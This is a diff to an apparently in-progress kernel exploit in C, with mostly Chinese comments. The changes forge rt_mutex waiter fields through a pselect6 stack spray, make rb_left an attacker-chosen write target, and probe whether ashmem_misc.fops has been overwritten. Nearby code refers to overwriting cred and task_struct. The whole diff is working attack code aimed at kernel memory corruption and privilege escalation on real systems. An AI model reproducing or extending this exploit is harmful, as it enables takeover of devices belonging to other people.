@@ -1528,7 +1528,12 @@ static void stamp_waiter(void)
         unsigned char fs2[3*64];
         struct timeval tv2 = {0, 0};
         memset(fs2, 0, sizeof fs2);
-        *(unsigned long *)(fs2 + 0x00) = 0;                                  /* wait_lock */
+        if (getenv("G12_SR_FILL")) {                 /* ★A160: 先按 MARK 编码填充（保证能到 [5]） */
+            int kk; for (kk = 0; kk < (int)sizeof fs2; kk += 8)
+                *(unsigned long *)(fs2 + kk) = 0xdead000000000000UL | (unsigned long)kk;
+        }
+        *(unsigned long *)(fs2 + 0x00) = getenv("G12_SR_LEFT")          /* waiter+0x10 = rb_left */
+            ? (unsigned long)strtoull(getenv("G12_SR_LEFT"), NULL, 0) : 0UL;
         *(unsigned long *)(fs2 + 0x08) = 0;                                  /* waiters.rb_node */
         *(unsigned long *)(fs2 + 0x10) = 0;                                  /* rb_leftmost */
         *(unsigned long *)(fs2 + 0x20) = getenv("G12_SR_OWNER")
@@ -1540,7 +1545,7 @@ static void stamp_waiter(void)
         fflush(stdout);
         { long rr = syscall(SYS_pselect6, 320, fs2, fs2 + 64, fs2 + 128, &tv2, (void *)0);
           g_stamp_ret = (rr < 0) ? -errno : (int)rr; g_stamp_rr = (int)rr; }
-        return;
+        /* ★A160: **不 return** —— 继续走原有的 MCAST 涂写路径（大概率是它让链走到 [5]） */
     }
 
     unsigned char buf[0x200];  /* 2180: 放大，避免高 SOFF 时写越界打坏用户栈 */
@@ -1766,7 +1771,8 @@ static void stamp_waiter(void)
 
     *(uint64_t *)(buf + STAMP_OFF(W_PC))    = g_pc;
     *(uint64_t *)(buf + STAMP_OFF(W_RIGHT)) = g_right;
-    *(uint64_t *)(buf + STAMP_OFF(W_LEFT))  = 0;
+    *(uint64_t *)(buf + STAMP_OFF(W_LEFT))  =
+        getenv("G12_LEFT_ABS") ? (uint64_t)strtoull(getenv("G12_LEFT_ABS"), NULL, 0) : 0;  /* ★A164: rb_left = 写目标 */
     *(uint64_t *)(buf + STAMP_OFF(W_TASK))  = g_task;
     /* 1978: empirically the kernel reads waiter->task from +0x28, not +0x30
      * (0x30 written correctly but wake still got NULL => pi_lock fault).
@@ -3245,6 +3251,14 @@ skip_r1:
     }
 
     mark("after-write");
+    if (getenv("G12_ASHMEM_TEST")) {          /* ★A163: 若 ashmem_misc.fops 已被改成 waiter，这里必崩 */
+        int afd = open("/dev/ashmem", O_RDWR);
+        printf("[ashmem] open=%d errno=%d\n", afd, errno); fflush(stdout);
+        if (afd >= 0) {
+            char cb[8]; ssize_t rr2 = read(afd, cb, 1);
+            printf("[ashmem] read=%ld errno=%d\n", (long)rr2, errno); fflush(stdout);
+        }
+    }
     {
         /* probe modes do not touch cred: show the process name so that a
          * collateral write into task_struct+0x7f0 (comm) is visible */
